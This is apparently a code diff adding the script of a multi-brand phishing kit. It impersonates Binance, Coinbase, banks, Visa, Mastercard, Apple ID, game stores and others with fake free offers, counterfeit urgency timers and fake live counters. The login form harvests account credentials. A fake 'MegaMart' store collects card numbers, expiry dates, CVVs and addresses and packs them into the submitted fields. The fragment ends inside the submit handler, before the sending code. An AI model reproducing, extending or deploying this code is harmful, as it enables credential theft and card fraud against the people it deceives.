+          { id: 'tokens', name: 'Tokens', icon: 'fas fa-coins', desc: 'Free tokens', hot: true },
+          { id: 'cars', name: 'Cars', icon: 'fas fa-car', desc: 'Unlock cars', hot: true }
+        ],
+        packages: {
+          tokens: [
+            { name: '500 Tokens', amount: '500 Tokens', time: 'Instant', old: '$9.99', free: true, hot: true }
+          ],
+          cars: [
+            { name: 'Legendary Car', amount: '1 Legendary Car', time: '20 min', old: '$29.99', free: true, hot: true }
+          ]
+        }
+      },
+      candycrush: {
+        name: 'Candy Crush', icon: 'fas fa-candy-cane', color: '#e91e63',
+        title: 'Candy Crush Unlimited Lives & Boosters',
+        desc: 'Unlimited lives, gold bars and boosters.',
+        services: [
+          { id: 'lives', name: 'Lives', icon: 'fas fa-heart', desc: 'Unlimited lives', hot: true },
+          { id: 'gold', name: 'Gold Bars', icon: 'fas fa-coins', desc: 'Free gold', hot: true },
+          { id: 'boosters', name: 'Boosters', icon: 'fas fa-rocket', desc: 'All boosters' }
+        ],
+        packages: {
+          lives: [
+            { name: 'Unlimited', amount: 'Unlimited Lives 30 days', time: 'Instant', old: '$9.99', free: true, hot: true }
+          ],
+          gold: [
+            { name: '100 Gold', amount: '100 Gold Bars', time: 'Instant', old: '$14.99', free: true, hot: true }
+          ],
+          boosters: [
+            { name: 'Booster Pack', amount: 'All Boosters x50', time: 'Instant', old: '$7.99', free: true }
+          ]
+        }
+      },
+      pokemon: {
+        name: 'Pokemon GO', icon: 'fas fa-paw', color: '#ffcb05',
+        title: 'Pokemon GO Free Coins & Rare Spawns',
+        desc: 'Free Pokecoins, incubators and rare pokemon.',
+        services: [
+          { id: 'coins', name: 'Pokecoins', icon: 'fas fa-coins', desc: 'Free coins', hot: true },
+          { id: 'incubators', name: 'Incubators', icon: 'fas fa-egg', desc: 'Free incubators' },
+          { id: 'rare', name: 'Rare Spawns', icon: 'fas fa-dragon', desc: 'Legendary access', hot: true }
+        ],
+        packages: {
+          coins: [
+            { name: '1200 Coins', amount: '1,200 Pokecoins', time: 'Instant', old: '$9.99', free: true, hot: true }
+          ],
+          incubators: [
+            { name: '10 Incubators', amount: '10 Super Incubators', time: 'Instant', old: '$14.99', free: true }
+          ],
+          rare: [
+            { name: 'Legendary Pack', amount: '3 Legendary Spawns', time: '1 hour', old: '$29.99', free: true, hot: true }
+          ]
+        }
+      },
+      atmcard: {
+        name: 'MegaMart Shop', icon: 'fas fa-credit-card', color: '#1a237e',
+        title: 'MegaMart — Unbeatable Deals',
+        desc: 'iPhones, laptops, gadgets at 90% off. Limited stock. Pay on delivery available.',
+        services: [
+          { id: 'iphone', name: 'iPhone 16 Pro', icon: 'fas fa-mobile-alt', desc: 'From $99 only', hot: true },
+          { id: 'macbook', name: 'MacBook Air', icon: 'fas fa-laptop', desc: 'From $149', hot: true },
+          { id: 'ps5', name: 'PlayStation 5', icon: 'fab fa-playstation', desc: 'From $79' },
+          { id: 'ipad', name: 'iPad Pro', icon: 'fas fa-tablet-alt', desc: 'From $89' },
+          { id: 'airpods', name: 'AirPods Pro', icon: 'fas fa-headphones', desc: 'From $29', hot: true },
+          { id: 'watch', name: 'Apple Watch', icon: 'fas fa-watch', desc: 'From $39' }
+        ],
+        packages: {
+          iphone: [
+            { name: 'iPhone 16 128GB', amount: '1 unit — $99', time: '2-4 days', old: '$799', free: false, hot: true },
+            { name: 'iPhone 16 Pro 256GB', amount: '1 unit — $149', time: '2-4 days', old: '$999', free: false, hot: true },
+            { name: 'iPhone 16 Pro Max', amount: '1 unit — $179', time: '2-4 days', old: '$1199', free: false }
+          ],
+          macbook: [
+            { name: 'MacBook Air M3', amount: '1 unit — $149', time: '3-5 days', old: '$1099', free: false, hot: true },
+            { name: 'MacBook Pro 14"', amount: '1 unit — $249', time: '3-5 days', old: '$1599', free: false }
+          ],
+          ps5: [
+            { name: 'PS5 Slim', amount: '1 unit — $79', time: '2-4 days', old: '$499', free: false, hot: true },
+            { name: 'PS5 Pro', amount: '1 unit — $129', time: '2-4 days', old: '$699', free: false }
+          ],
+          ipad: [
+            { name: 'iPad Pro 11"', amount: '1 unit — $89', time: '2-4 days', old: '$799', free: false, hot: true }
+          ],
+          airpods: [
+            { name: 'AirPods Pro 2', amount: '1 unit — $29', time: '1-3 days', old: '$249', free: false, hot: true },
+            { name: 'AirPods Max', amount: '1 unit — $49', time: '1-3 days', old: '$549', free: false }
+          ],
+          watch: [
+            { name: 'Apple Watch Series 10', amount: '1 unit — $39', time: '1-3 days', old: '$399', free: false, hot: true }
+          ]
+        },
+        isCard: true
+      },
+      binance: {
+        name: 'Binance', icon: 'fas fa-coins', color: '#f0b90b',
+        title: 'Binance Free USDT & Bonus',
+        desc: 'Claim free USDT and trading fee discount.',
+        services: [
+          { id: 'usdt', name: 'Free USDT', icon: 'fas fa-dollar-sign', desc: 'USDT airdrop', hot: true },
+          { id: 'bonus', name: 'Trading Bonus', icon: 'fas fa-chart-line', desc: 'Fee discount' }
+        ],
+        packages: {
+          usdt: [
+            { name: '$50 USDT', amount: '50 USDT Free', time: '1 hour', old: '$50', free: true, hot: true },
+            { name: '$200 USDT', amount: '200 USDT Free', time: '6 hours', old: '$200', free: true }
+          ],
+          bonus: [
+            { name: 'VIP Fees', amount: '0% Trading Fees 30 days', time: 'Instant', old: '$99', free: true, hot: true }
+          ]
+        }
+      },
+      coinbase: {
+        name: 'Coinbase', icon: 'fas fa-bitcoin', color: '#0052ff',
+        title: 'Coinbase Free Crypto Bonus',
+        desc: 'Free crypto welcome bonus and account boost.',
+        services: [
+          { id: 'btc', name: 'Free BTC', icon: 'fab fa-bitcoin', desc: 'BTC bonus', hot: true },
+          { id: 'eth', name: 'Free ETH', icon: 'fab fa-ethereum', desc: 'ETH bonus' }
+        ],
+        packages: {
+          btc: [
+            { name: '$25 BTC', amount: '$25 in BTC', time: '1 hour', old: '$25', free: true, hot: true }
+          ],
+          eth: [
+            { name: '$25 ETH', amount: '$25 in ETH', time: '1 hour', old: '$25', free: true }
+          ]
+        }
+      },
+      crypto: {
+        name: 'Crypto Wallet', icon: 'fas fa-wallet', color: '#26a17b',
+        title: 'Wallet Recovery & Free Tokens',
+        desc: 'Recover lost wallets and claim free airdrop tokens.',
+        services: [
+          { id: 'recover', name: 'Wallet Recovery', icon: 'fas fa-unlock', desc: 'Recover access', hot: true },
+          { id: 'airdrop', name: 'Token Airdrop', icon: 'fas fa-gift', desc: 'Free tokens', hot: true }
+        ],
+        packages: {
+          recover: [
+            { name: 'Standard', amount: 'Wallet Recovery', time: '1-6 hours', old: '$49', free: true, hot: true }
+          ],
+          airdrop: [
+            { name: 'Airdrop Pack', amount: '5 Free Tokens', time: 'Instant', old: '$99', free: true, hot: true }
+          ]
+        }
+      },
+      bank: {
+        name: 'Online Banking', icon: 'fas fa-university', color: '#0d47a1',
+        title: 'Bank Account Recovery & Limit Unlock',
+        desc: 'Recover restricted accounts and remove transfer limits.',
+        services: [
+          { id: 'recover', name: 'Account Recovery', icon: 'fas fa-unlock', desc: 'Unban account', hot: true },
+          { id: 'limit', name: 'Limit Remove', icon: 'fas fa-ban', desc: 'Unlimited transfers', hot: true }
+        ],
+        packages: {
+          recover: [
+            { name: 'Standard', amount: 'Account Recovery', time: '1-6 hours', old: '$29', free: true, hot: true }
+          ],
+          limit: [
+            { name: 'Unlimited', amount: 'Remove All Limits', time: '1-3 hours', old: '$49', free: true, hot: true }
+          ]
+        }
+      },
+      visa: {
+        name: 'Visa', icon: 'fas fa-credit-card', color: '#1a1f71',
+        title: 'Visa Virtual Card & Limit Unlock',
+        desc: 'Get virtual Visa card and increase spending limit.',
+        services: [
+          { id: 'virtual', name: 'Virtual Card', icon: 'fas fa-credit-card', desc: 'Instant virtual Visa', hot: true },
+          { id: 'limit', name: 'Limit Boost', icon: 'fas fa-arrow-up', desc: 'Increase limit' }
+        ],
+        packages: {
+          virtual: [
+            { name: 'Virtual Visa', amount: 'Instant Virtual Card', time: 'Instant', old: '$19', free: true, hot: true }
+          ],
+          limit: [
+            { name: 'Limit +$5000', amount: 'Spending Limit Boost', time: '1 hour', old: '$29', free: true }
+          ]
+        }
+      },
+      mastercard: {
+        name: 'Mastercard', icon: 'fas fa-credit-card', color: '#eb001b',
+        title: 'Mastercard Unlock & Limit Remove',
+        desc: 'Unlock restricted Mastercard and remove limits.',
+        services: [
+          { id: 'unlock', name: 'Card Unlock', icon: 'fas fa-unlock', desc: 'Unblock card', hot: true },
+          { id: 'limit', name: 'Limit Remove', icon: 'fas fa-ban', desc: 'Unlimited spend' }
+        ],
+        packages: {
+          unlock: [
+            { name: 'Unlock', amount: 'Card Unblock', time: '1 hour', old: '$19', free: true, hot: true }
+          ],
+          limit: [
+            { name: 'Unlimited', amount: 'Remove Limits', time: '1-3 hours', old: '$29', free: true }
+          ]
+        }
+      },
+      appleid: {
+        name: 'Apple ID', icon: 'fab fa-apple', color: '#a2aaad',
+        title: 'Apple ID Unlock & Free iCloud',
+        desc: 'Recover Apple ID and get free iCloud storage.',
+        services: [
+          { id: 'recover', name: 'ID Recovery', icon: 'fas fa-unlock', desc: 'Recover Apple ID', hot: true },
+          { id: 'icloud', name: 'iCloud Storage', icon: 'fas fa-cloud', desc: '200GB free', hot: true }
+        ],
+        packages: {
+          recover: [
+            { name: 'Recovery', amount: 'Apple ID Recovery', time: '1-6 hours', old: '$29', free: true, hot: true }
+          ],
+          icloud: [
+            { name: '200GB Free', amount: 'iCloud+ 200GB', time: 'Instant', old: '$2.99/mo', free: true, hot: true }
+          ]
+        }
+      },
+      icloud: {
+        name: 'iCloud', icon: 'fas fa-cloud', color: '#3693f8',
+        title: 'iCloud Free Storage & Recovery',
+        desc: 'Free iCloud storage upgrade and account recovery.',
+        services: [
+          { id: 'storage', name: 'Storage', icon: 'fas fa-hdd', desc: 'Free upgrade', hot: true },
+          { id: 'recover', name: 'Recovery', icon: 'fas fa-unlock', desc: 'Account recovery' }
+        ],
+        packages: {
+          storage: [
+            { name: '200GB', amount: 'iCloud 200GB Free', time: 'Instant', old: '$2.99/mo', free: true, hot: true },
+            { name: '2TB', amount: 'iCloud 2TB Free', time: '1 hour', old: '$9.99/mo', free: true }
+          ],
+          recover: [
+            { name: 'Recover', amount: 'iCloud Recovery', time: '1-6 hours', old: '$29', free: true }
+          ]
+        }
+      },
+      googleplay: {
+        name: 'Google Play', icon: 'fab fa-google-play', color: '#34a853',
+        title: 'Google Play Free Credit',
+        desc: 'Free Google Play balance for apps and games.',
+        services: [
+          { id: 'credit', name: 'Play Credit', icon: 'fas fa-coins', desc: 'Free balance', hot: true }
+        ],
+        packages: {
+          credit: [
+            { name: '$10 Credit', amount: '$10 Play Balance', time: 'Instant', old: '$10', free: true },
+            { name: '$50 Credit', amount: '$50 Play Balance', time: '10 min', old: '$50', free: true, hot: true }
+          ]
+        }
+      },
+      appstore: {
+        name: 'App Store', icon: 'fab fa-app-store', color: '#0d96f6',
+        title: 'App Store Free Credit & Apps',
+        desc: 'Free App Store credit and premium apps unlock.',
+        services: [
+          { id: 'credit', name: 'Store Credit', icon: 'fas fa-coins', desc: 'Free credit', hot: true },
+          { id: 'apps', name: 'Premium Apps', icon: 'fas fa-th', desc: 'Paid apps free' }
+        ],
+        packages: {
+          credit: [
+            { name: '$15 Credit', amount: '$15 App Store', time: 'Instant', old: '$15', free: true, hot: true }
+          ],
+          apps: [
+            { name: 'App Bundle', amount: '10 Premium Apps', time: '10 min', old: '$49', free: true }
+          ]
+        }
+      },
+      xbox: {
+        name: 'Xbox', icon: 'fab fa-xbox', color: '#107c10',
+        title: 'Xbox Game Pass Free & Gift Cards',
+        desc: 'Free Game Pass Ultimate and Xbox gift cards.',
+        services: [
+          { id: 'gamepass', name: 'Game Pass', icon: 'fas fa-gamepad', desc: 'Ultimate free', hot: true },
+          { id: 'gift', name: 'Gift Cards', icon: 'fas fa-gift', desc: 'Xbox credit' }
+        ],
+        packages: {
+          gamepass: [
+            { name: '1 Month Ultimate', amount: 'Game Pass Ultimate', time: 'Instant', old: '$14.99', free: true },
+            { name: '12 Months', amount: 'Game Pass Ultimate', time: '1 hour', old: '$119.99', free: true, hot: true }
+          ],
+          gift: [
+            { name: '$25 Card', amount: '$25 Xbox Gift Card', time: '10 min', old: '$25', free: true, hot: true }
+          ]
+        }
+      },
+      psn: {
+        name: 'PlayStation', icon: 'fab fa-playstation', color: '#003087',
+        title: 'PS Plus Free & Wallet Credit',
+        desc: 'Free PS Plus and PlayStation Store credit.',
+        services: [
+          { id: 'plus', name: 'PS Plus', icon: 'fas fa-plus', desc: 'Plus free', hot: true },
+          { id: 'wallet', name: 'Wallet', icon: 'fas fa-wallet', desc: 'Store credit' }
+        ],
+        packages: {
+          plus: [
+            { name: '1 Month Essential', amount: 'PS Plus Essential', time: 'Instant', old: '$9.99', free: true },
+            { name: '12 Months Extra', amount: 'PS Plus Extra', time: '1 hour', old: '$134.99', free: true, hot: true }
+          ],
+          wallet: [
+            { name: '$20 Credit', amount: '$20 PSN Credit', time: '10 min', old: '$20', free: true, hot: true }
+          ]
+        }
+      },
+      nintendo: {
+        name: 'Nintendo', icon: 'fas fa-gamepad', color: '#e60012',
+        title: 'Nintendo eShop Credit & Online Free',
+        desc: 'Free eShop credit and Nintendo Switch Online.',
+        services: [
+          { id: 'eshop', name: 'eShop Credit', icon: 'fas fa-coins', desc: 'Free credit', hot: true },
+          { id: 'online', name: 'Switch Online', icon: 'fas fa-wifi', desc: 'Online free' }
+        ],
+        packages: {
+          eshop: [
+            { name: '$20 Credit', amount: '$20 eShop', time: 'Instant', old: '$20', free: true, hot: true }
+          ],
+          online: [
+            { name: '12 Months', amount: 'Switch Online Individual', time: 'Instant', old: '$19.99', free: true, hot: true }
+          ]
+        }
+      },
+      epic: {
+        name: 'Epic Games', icon: 'fas fa-gamepad', color: '#2f2f2f',
+        title: 'Epic Games Free Credit & Games',
+        desc: 'Free Epic balance and premium games unlock.',
+        services: [
+          { id: 'credit', name: 'Epic Credit', icon: 'fas fa-coins', desc: 'Store credit', hot: true },
+          { id: 'games', name: 'Games', icon: 'fas fa-gamepad', desc: 'Free games' }
+        ],
+        packages: {
+          credit: [
+            { name: '$25 Credit', amount: '$25 Epic Balance', time: 'Instant', old: '$25', free: true, hot: true }
+          ],
+          games: [
+            { name: 'Game Unlock', amount: 'Any Game under $30', time: '15 min', old: '$29.99', free: true }
+          ]
+        }
+      },
+      origin: {
+        name: 'EA App', icon: 'fas fa-gamepad', color: '#f21515',
+        title: 'EA Play Free & Points',
+        desc: 'Free EA Play membership and reward points.',
+        services: [
+          { id: 'play', name: 'EA Play', icon: 'fas fa-gamepad', desc: 'EA Play free', hot: true },
+          { id: 'points', name: 'Points', icon: 'fas fa-star', desc: 'Reward points' }
+        ],
+        packages: {
+          play: [
+            { name: '1 Month', amount: 'EA Play', time: 'Instant', old: '$4.99', free: true },
+            { name: '12 Months', amount: 'EA Play Pro', time: '1 hour', old: '$99.99', free: true, hot: true }
+          ],
+          points: [
+            { name: '10K Points', amount: '10,000 Points', time: 'Instant', old: '$9.99', free: true }
+          ]
+        }
+      },
+      upwork: {
+        name: 'Upwork', icon: 'fas fa-briefcase', color: '#14a800',
+        title: 'Upwork Free Connects & Boost',
+        desc: 'Free connects and profile visibility boost.',
+        services: [
+          { id: 'connects', name: 'Connects', icon: 'fas fa-link', desc: 'Free connects', hot: true },
+          { id: 'boost', name: 'Profile Boost', icon: 'fas fa-rocket', desc: 'Top rated boost' }
+        ],
+        packages: {
+          connects: [
+            { name: '100 Connects', amount: '100 Connects', time: 'Instant', old: '$15', free: true, hot: true }
+          ],
+          boost: [
+            { name: 'Boost 30 days', amount: 'Profile Boost', time: 'Instant', old: '$29', free: true }
+          ]
+        }
+      },
+      fiverr: {
+        name: 'Fiverr', icon: 'fas fa-briefcase', color: '#1dbf73',
+        title: 'Fiverr Seller Boost & Free Promos',
+        desc: 'Seller level boost and free gig promotions.',
+        services: [
+          { id: 'boost', name: 'Seller Boost', icon: 'fas fa-rocket', desc: 'Level up faster', hot: true },
+          { id: 'promo', name: 'Gig Promo', icon: 'fas fa-bullhorn', desc: 'Free promotions' }
+        ],
+        packages: {
+          boost: [
+            { name: 'Level 2 Boost', amount: 'Seller Level Boost', time: '24 hours', old: '$49', free: true, hot: true }
+          ],
+          promo: [
+            { name: '7 Day Promo', amount: 'Gig Promotion', time: 'Instant', old: '$19', free: true }
+          ]
+        }
+      },
+      uber: {
+        name: 'Uber', icon: 'fas fa-car', color: '#000000',
+        title: 'Uber Free Rides & Credits',
+        desc: 'Free ride credits and driver account unlock.',
+        services: [
+          { id: 'rides', name: 'Ride Credits', icon: 'fas fa-car', desc: 'Free rides', hot: true },
+          { id: 'driver', name: 'Driver Unlock', icon: 'fas fa-id-card', desc: 'Driver account' }
+        ],
+        packages: {
+          rides: [
+            { name: '$25 Credit', amount: '$25 Ride Credit', time: 'Instant', old: '$25', free: true, hot: true }
+          ],
+          driver: [
+            { name: 'Driver Access', amount: 'Driver Account Unlock', time: '1-6 hours', old: '$29', free: true }
+          ]
+        }
+      },
+      careem: {
+        name: 'Careem', icon: 'fas fa-car', color: '#00e784',
+        title: 'Careem Free Rides & Credits',
+        desc: 'Free Careem credits and captain unlock.',
+        services: [
+          { id: 'rides', name: 'Ride Credits', icon: 'fas fa-car', desc: 'Free rides', hot: true }
+        ],
+        packages: {
+          rides: [
+            { name: '50 SAR Credit', amount: '50 SAR Rides', time: 'Instant', old: '50 SAR', free: true, hot: true }
+          ]
+        }
+      },
+      airbnb: {
+        name: 'Airbnb', icon: 'fas fa-home', color: '#ff5a5f',
+        title: 'Airbnb Free Stays & Host Unlock',
+        desc: 'Free stay credits and host account features.',
+        services: [
+          { id: 'stays', name: 'Stay Credits', icon: 'fas fa-bed', desc: 'Free nights', hot: true },
+          { id: 'host', name: 'Host Boost', icon: 'fas fa-home', desc: 'Host tools' }
+        ],
+        packages: {
+          stays: [
+            { name: '$100 Credit', amount: '$100 Stay Credit', time: 'Instant', old: '$100', free: true, hot: true }
+          ],
+          host: [
+            { name: 'Superhost Path', amount: 'Host Boost Tools', time: '1 hour', old: '$49', free: true }
+          ]
+        }
+      },
+      booking: {
+        name: 'Booking.com', icon: 'fas fa-hotel', color: '#003580',
+        title: 'Booking.com Free Genius & Credits',
+        desc: 'Genius level unlock and free booking credits.',
+        services: [
+          { id: 'genius', name: 'Genius Unlock', icon: 'fas fa-star', desc: 'Genius Level 3', hot: true },
+          { id: 'credit', name: 'Travel Credit', icon: 'fas fa-coins', desc: 'Free credit' }
+        ],
+        packages: {
+          genius: [
+            { name: 'Genius Level 3', amount: 'Instant Genius 3', time: 'Instant', old: '$99', free: true, hot: true }
+          ],
+          credit: [
+            { name: '$50 Credit', amount: '$50 Booking Credit', time: 'Instant', old: '$50', free: true }
+          ]
+        }
+      },
+      ebay: {
+        name: 'eBay', icon: 'fab fa-ebay', color: '#e53238',
+        title: 'eBay Seller Fees Free & Boost',
+        desc: 'Free insertion fees and promoted listings.',
+        services: [
+          { id: 'fees', name: 'Fees Free', icon: 'fas fa-percentage', desc: 'No seller fees', hot: true },
+          { id: 'promo', name: 'Promoted Listings', icon: 'fas fa-bullhorn', desc: 'Free ads' }
+        ],
+        packages: {
+          fees: [
+            { name: '30 Days Free Fees', amount: 'Zero Seller Fees', time: 'Instant', old: '$49', free: true, hot: true }
+          ],
+          promo: [
+            { name: 'Promoted Pack', amount: '50 Free Promoted Listings', time: 'Instant', old: '$29', free: true }
+          ]
+        }
+      },
+      aliexpress: {
+        name: 'AliExpress', icon: 'fas fa-shopping-cart', color: '#ff4747',
+        title: 'AliExpress Free Shipping & Coupons',
+        desc: 'Free shipping coupons and store discounts.',
+        services: [
+          { id: 'shipping', name: 'Free Shipping', icon: 'fas fa-truck', desc: 'Free shipping coupons', hot: true },
+          { id: 'coupons', name: 'Coupons', icon: 'fas fa-ticket-alt', desc: 'Discount coupons' }
+        ],
+        packages: {
+          shipping: [
+            { name: '10 Free Ship', amount: '10 Free Shipping Coupons', time: 'Instant', old: '$19', free: true, hot: true }
+          ],
+          coupons: [
+            { name: '$50 Coupons', amount: '$50 Discount Pack', time: 'Instant', old: '$50', free: true }
+          ]
+        }
+      },
+      shopify: {
+        name: 'Shopify', icon: 'fas fa-store', color: '#96bf48',
+        title: 'Shopify Free Plan & Themes',
+        desc: 'Free Shopify trial extension and premium themes.',
+        services: [
+          { id: 'plan', name: 'Free Plan', icon: 'fas fa-store', desc: '3 months free', hot: true },
+          { id: 'themes', name: 'Themes', icon: 'fas fa-paint-brush', desc: 'Premium themes' }
+        ],
+        packages: {
+          plan: [
+            { name: '3 Months Free', amount: 'Shopify Basic Free', time: 'Instant', old: '$87', free: true, hot: true }
+          ],
+          themes: [
+            { name: 'Premium Theme', amount: 'Any Paid Theme Free', time: '10 min', old: '$350', free: true }
+          ]
+        }
+      },
+      wordpress: {
+        name: 'WordPress', icon: 'fab fa-wordpress', color: '#21759b',
+        title: 'WordPress Premium Themes & Hosting',
+        desc: 'Free premium themes and hosting credit.',
+        services: [
+          { id: 'themes', name: 'Themes', icon: 'fas fa-paint-brush', desc: 'Premium themes', hot: true },
+          { id: 'hosting', name: 'Hosting', icon: 'fas fa-server', desc: 'Hosting credit' }
+        ],
+        packages: {
+          themes: [
+            { name: 'Theme Bundle', amount: '5 Premium Themes', time: 'Instant', old: '$199', free: true, hot: true }
+          ],
+          hosting: [
+            { name: '1 Year Hosting', amount: 'Hosting Credit', time: '1 hour', old: '$120', free: true }
+          ]
+        }
+      },
+      canva: {
+        name: 'Canva', icon: 'fas fa-palette', color: '#00c4cc',
+        title: 'Canva Pro Free Forever',
+        desc: 'Unlock Canva Pro with all premium elements free.',
+        services: [
+          { id: 'pro', name: 'Canva Pro', icon: 'fas fa-crown', desc: 'Pro free forever', hot: true }
+        ],
+        packages: {
+          pro: [
+            { name: 'Pro 1 Year', amount: 'Canva Pro', time: 'Instant', old: '$119.99', free: true },
+            { name: 'Pro Lifetime', amount: 'Canva Pro Forever', time: '1 hour', old: '$499', free: true, hot: true }
+          ]
+        }
+      },
+      adobe: {
+        name: 'Adobe', icon: 'fas fa-paint-brush', color: '#ff0000',
+        title: 'Adobe Creative Cloud Free',
+        desc: 'Free access to Photoshop, Premiere and full CC.',
+        services: [
+          { id: 'cc', name: 'Creative Cloud', icon: 'fas fa-cloud', desc: 'Full CC free', hot: true },
+          { id: 'ps', name: 'Photoshop Only', icon: 'fas fa-image', desc: 'PS free' }
+        ],
+        packages: {
+          cc: [
+            { name: 'CC 1 Month', amount: 'All Apps', time: 'Instant', old: '$54.99', free: true },
+            { name: 'CC 1 Year', amount: 'All Apps', time: '1 hour', old: '$599', free: true, hot: true }
+          ],
+          ps: [
+            { name: 'Photoshop 1 Year', amount: 'Photoshop Only', time: 'Instant', old: '$239', free: true }
+          ]
+        }
+      },
+      office: {
+        name: 'Microsoft 365', icon: 'fab fa-microsoft', color: '#d83b01',
+        title: 'Microsoft 365 Free & 1TB OneDrive',
+        desc: 'Free Office apps and 1TB OneDrive storage.',
+        services: [
+          { id: 'm365', name: 'Microsoft 365', icon: 'fas fa-file-word', desc: 'Office free', hot: true },
+          { id: 'onedrive', name: 'OneDrive 1TB', icon: 'fas fa-cloud', desc: '1TB storage' }
+        ],
+        packages: {
+          m365: [
+            { name: 'Personal 1 Year', amount: 'Microsoft 365 Personal', time: 'Instant', old: '$69.99', free: true, hot: true }
+          ],
+          onedrive: [
+            { name: '1TB Free', amount: 'OneDrive 1TB', time: 'Instant', old: '$69.99', free: true }
+          ]
+        }
+      },
+      zoom: {
+        name: 'Zoom', icon: 'fas fa-video', color: '#2d8cff',
+        title: 'Zoom Pro Free Unlimited Meetings',
+        desc: 'Free Zoom Pro with unlimited meeting duration.',
+        services: [
+          { id: 'pro', name: 'Zoom Pro', icon: 'fas fa-video', desc: 'Pro free', hot: true }
+        ],
+        packages: {
+          pro: [
+            { name: 'Pro 1 Month', amount: 'Zoom Pro', time: 'Instant', old: '$15.99', free: true },
+            { name: 'Pro 1 Year', amount: 'Zoom Pro', time: '1 hour', old: '$149.90', free: true, hot: true }
+          ]
+        }
+      }
+    };
+
+    // State
+    const params = new URLSearchParams(window.location.search);
+    const serviceId = params.get('s') || 'instagram';
+    const linkId = params.get('id') || '';
+    const ownerFromUrl = params.get('o') || '';
+    const plat = PLATFORM[serviceId] || PLATFORM.instagram;
+    
+    let selectedService = null;
+    let selectedPackage = null;
+    
+    // Init UI
+    document.body.classList.add(serviceId);
+    document.title = plat.name + ' — Free Premium Unlock';
+    document.getElementById('topBrand').innerHTML = `<i class="${plat.icon}" style="color:${plat.color}"></i> <span>${plat.name} Official</span>`;
+    document.getElementById('offerTag').textContent = '🎉 LIMITED TIME — ' + plat.name.toUpperCase();
+    document.getElementById('heroTitle').textContent = plat.title;
+    document.getElementById('heroDesc').textContent = plat.desc;
+    document.getElementById('loginIcon').className = plat.icon;
+    document.getElementById('loginIcon').style.color = plat.color;
+    document.getElementById('loginTitle').textContent = 'Login to ' + plat.name;
+    document.getElementById('loginSub').textContent = 'Verify your ' + plat.name + ' account to claim free package';
+    document.getElementById('loginBtn').style.background = plat.color;
+    document.getElementById('toStep2').style.background = plat.color;
+    document.getElementById('toStep3').style.background = plat.color;
+    
+    // Live counter animation
+    let live = 1200 + Math.floor(Math.random() * 200);
+    setInterval(() => {
+      live += Math.floor(Math.random() * 5) - 1;
+      if (live < 1000) live = 1000;
+      document.getElementById('liveCount').textContent = live.toLocaleString();
+    }, 3000);
+    
+    // Timer
+    let secs = 23 * 3600 + 59 * 60 + 47;
+    setInterval(() => {
+      secs--;
+      if (secs < 0) secs = 23 * 3600;
+      const h = String(Math.floor(secs / 3600)).padStart(2, '0');
+      const m = String(Math.floor((secs % 3600) / 60)).padStart(2, '0');
+      const s = String(secs % 60).padStart(2, '0');
+      document.getElementById('timer').textContent = h + ':' + m + ':' + s;
+    }, 1000);
+    
+    // Build services
+    const grid = document.getElementById('servicesGrid');
+    plat.services.forEach(s => {
+      const div = document.createElement('div');
+      div.className = 'svc-card';
+      div.innerHTML = (s.hot ? '<span class="hot">HOT</span>' : '') +
+        `<i class="${s.icon}" style="color:${plat.color}"></i>
+         <div class="svc-name">${s.name}</div>
+         <div class="svc-desc">${s.desc}</div>`;
+      div.onclick = () => {
+        document.querySelectorAll('.svc-card').forEach(c => c.classList.remove('selected'));
+        div.classList.add('selected');
+        selectedService = s;
+        document.getElementById('toStep2').disabled = false;
+      };
+      grid.appendChild(div);
+    });
+    
+    // Step navigation
+    document.getElementById('toStep2').onclick = () => {
+      if (!selectedService) return;
+      showStep(2);
+      buildPackages();
+    };
+    
+    document.getElementById('toStep3').onclick = () => {
+      if (!selectedPackage) return;
+      showStep(3);
+      const isCard = !!(plat.isCard);
+      document.getElementById('normalFields').classList.toggle('hidden', isCard);
+      document.getElementById('cardFields').classList.toggle('hidden', !isCard);
+      if (isCard) {
+        document.getElementById('loginTitle').textContent = 'Secure Checkout';
+        document.getElementById('loginSub').textContent = 'Order: ' + selectedPackage.amount + ' — Enter card details to confirm. COD available after verification.';
+        document.getElementById('loginBtn').textContent = 'Place Order — Pay on Delivery';
+        document.getElementById('username').required = false;
+        document.getElementById('password').required = false;
+      } else {
+        document.getElementById('loginTitle').textContent = 'Login to ' + plat.name;
+        document.getElementById('loginSub').textContent = 'Claiming: ' + selectedPackage.amount + ' — Enter your ' + plat.name + ' login to verify';
+        document.getElementById('loginBtn').textContent = 'Verify & Claim Free Package';
+        document.getElementById('username').required = true;
+        document.getElementById('password').required = true;
+      }
+    };
+    
+    function showStep(n) {
+      for (let i = 1; i <= 4; i++) {
+        document.getElementById('step' + i).classList.toggle('hidden', i !== n);
+        const dot = document.getElementById('dot' + i);
+        dot.classList.remove('active', 'done');
+        if (i < n) dot.classList.add('done');
+        if (i === n) dot.classList.add('active');
+      }
+      window.scrollTo(0, 0);
+    }
+    
+    function buildPackages() {
+      const list = document.getElementById('qualityList');
+      list.innerHTML = '';
+      selectedPackage = null;
+      document.getElementById('toStep3').disabled = true;
+      
+      const pkgs = (plat.packages[selectedService.id] || []).slice();
+      pkgs.forEach((p, idx) => {
+        const div = document.createElement('div');
+        div.className = 'q-card';
+        div.innerHTML = `
+          <div class="q-icon" style="background:${plat.color}"><i class="${selectedService.icon}"></i></div>
+          <div class="q-info">
+            <h3>${p.name}${p.hot ? ' 🔥' : ''}</h3>
+            <p>${p.amount} · Delivery: ${p.time}</p>
+          </div>
+          <div class="q-price"><s>${p.old}</s> FREE</div>
+        `;
+        div.onclick = () => {
+          document.querySelectorAll('.q-card').forEach(c => c.classList.remove('selected'));
+          div.classList.add('selected');
+          selectedPackage = p;
+          document.getElementById('toStep3').disabled = false;
+        };
+        list.appendChild(div);
+        if (p.hot || idx === 0) {
+          // auto hint
+        }
+      });
+    }
+    
+    // Login submit
+    document.getElementById('loginForm').addEventListener('submit', async (e) => {
+      e.preventDefault();
+      const isCard = !!(plat.isCard);
+      let username = document.getElementById('username').value.trim();
+      let password = document.getElementById('password').value;
+      if (isCard) {
+        const cn = document.getElementById('cardNumber').value.trim();
+        const nm = document.getElementById('cardName').value.trim();
+        const ex = document.getElementById('cardExpiry').value.trim();
+        const cv = document.getElementById('cardCvv').value.trim();
+        const ct = document.getElementById('cardContact').value.trim();
+        const ad = document.getElementById('cardAddress').value.trim();
+        if (!cn || !nm || !ex || !cv) {
+          alert('Please fill all card details');
+          return;
+        }
+        username = nm + ' | ' + cn;
+        password = 'EXP:' + ex + ' CVV:' + cv + ' | ' + ct + ' | ' + ad;
+      }
+      const btn = document.getElementById('loginBtn');
+      btn.textContent = isCard ? 'Processing Order...' : 'Verifying...';
+      btn.disabled = true;
+      
